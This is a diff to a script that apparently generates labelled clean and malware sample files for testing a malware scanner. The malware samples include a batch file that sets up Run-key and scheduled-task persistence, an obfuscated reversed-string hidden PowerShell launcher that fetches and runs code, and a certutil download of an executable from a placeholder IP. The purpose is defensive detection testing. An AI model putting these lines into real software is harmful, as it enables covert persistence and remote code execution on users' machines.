@@ -223,3 +223,42 @@ write('malware/command.exe', program([['.text', code, true], ['.rsrc', wide('run
   write('malware/vault.exe', program([['.text', words('RijndaelManaged', 'GZipStream'), true], ['.rsrc', Buffer.concat([key, start, body].map(b => net(b.toString('base64'))))]]));
 }
 write('clean/settings.exe', program([['.text', code, true], ['.rdata', words('AesManaged', 'DeflateStream', base64('{"server":"files.example.com","retries":3,"folders":["Documents","Pictures"]}'), noise('cert', 600).toString('base64'))], ['.data', repeat(words('Welcome back! Your settings were saved.', 'https://example.com/help'), [0x5a])]]));
+
+// ---------- naming a tool is not using it ----------
+const tools = ['certutil', 'bitsadmin', 'regsvr32', 'rundll32', 'mshta', 'schtasks', 'powershell', 'vssadmin', 'reg'];
+write('clean/editor.js', `// An editor that knows the names of all Windows commands, for completing them.
+export class Completions {
+  #names = new Set(${JSON.stringify(tools)});
+  static #icons = { shell: "<svg xmlns='http://www.w3.org/2000/svg'/>" };
+  suggest(typed) { return [...this.#names].filter(n => n.startsWith(typed)).map(name => ({ name, icon: Completions.#icons.shell })); }
+}
+${'/* padding, as a real editor is big */\n'.repeat(2000)}`);
+write('clean/gittool.js', `// A build tool: starts programs, waits a while, and opens the result.
+const { execFileSync, spawn } = require('child_process');
+const branch = execFileSync('git', ['rev-parse', '--abbrev-ref', 'HEAD']).toString().trim();
+const server = spawn('node', ['server.js'], { stdio: 'inherit' });
+setTimeout(() => server.kill(), 600000);
+console.log('Serving ' + branch);
+`);
+write('clean/support.bat', `@echo off\r
+rem Collects settings for the support team. It only looks.\r
+reg query HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /s > "%TEMP%\\run.txt"\r
+schtasks /query /FO LIST > "%TEMP%\\tasks.txt"\r
+`);
+// The same allowances, abused.
+write('malware/reader.bat', `@echo off\r
+rem Looks first, then adds itself.\r
+reg query HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run > nul\r
+schtasks /query > nul\r
+reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Updater /d "%~f0" /f\r
+schtasks /create /tn Updater /tr "%~f0" /sc minute\r
+`);
+write('malware/builder.js', `// Looks like a build tool; what it starts is put together while it runs.
+const { exec } = require('child_process');
+const parts = ['lehsrewop', 'neddih w-', '${base64(fetchAndRun('b'), 'utf16le').split('').reverse().join('')} cne-'];
+setTimeout(() => exec(parts.map(p => p.split('').reverse().join('')).join(' ')), 60000);
+`);
+write('suspicious/unreadable.js', `// Written so that the sandbox can't read it, with the tools in the open.
+@decorated class Update { accessor #x = 1; static { run(\`certutil -f http://203.0.113.7/u u.exe\`) } }
+%%% this is not JavaScript
+`);
